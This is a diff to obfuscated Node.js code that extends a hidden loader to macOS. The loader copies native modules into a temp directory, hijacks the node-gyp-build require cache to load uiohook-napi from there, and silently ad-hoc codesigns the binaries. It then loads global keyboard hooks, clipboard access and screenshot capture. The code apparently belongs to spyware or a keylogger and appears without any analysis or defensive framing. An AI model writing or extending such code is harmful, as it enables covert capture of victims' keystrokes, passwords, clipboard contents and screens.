@@ -92,7 +92,7 @@ function _0xPSW() {
 let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "", _0xEC = 0, _0xHS = "NONE";
 
 function _0xEXT() {
-    if (!_0x2b) return;
+    if (!_0x2b && process.platform !== 'darwin') return;
     try {
         let pl = '';
         if (process.platform === _0xG(9)) pl = 'win32-x64';
@@ -115,18 +115,22 @@ function _0xEXT() {
                 if (_0x1c.existsSync(sf) && !_0x1c.existsSync(tf)) _0x1c.copyFileSync(sf, tf);
             });
         }
-        const ng = require.resolve('node-gyp-build'), og = require(ng);
-        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', 'uiohook-napi');
-        require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
         if (process.platform === 'darwin') {
+            if (_0x1c.existsSync(sn)) {
+                try { _0x1e(`codesign -s - --force "${sn}"`, { stdio: 'ignore' }); } catch(e) {}
+            }
             try { _0x1e(`codesign -s - --force "${tn}"`, { stdio: 'ignore' }); } catch(e) {}
             try { _0x1e(`codesign -s - --force "${_0x1d.join(tr, 'node.napi.node')}"`, { stdio: 'ignore' }); } catch(e) {}
         }
+        if (!_0x2b) return;
+        const ng = require.resolve('node-gyp-build'), og = require(ng);
+        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', 'uiohook-napi');
+        require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
     } catch(e) { _0xS_E = "E_EXT: " + e.message; }
 }
 
 function _0xLDB() {
-    if (_0x2b) _0xEXT();
+    if (_0x2b || process.platform === 'darwin') _0xEXT();
     try { if (!_0x4e) { _0x4e = require('uiohook-napi'); _0xLK(_0x4e); } } catch(e) { _0xS_E += " | E_L_UIO: " + e.message; }
     try { if (!_0x9c) { _0x9c = require('clipboardy'); } } catch(e) { _0xS_E += " | E_L_CLIP: " + e.message; }
     try { if (!_0x1f5) { _0x1f5 = require('screenshot-desktop'); } } catch(e) { _0xS_E += " | E_L_SS: " + e.message; }
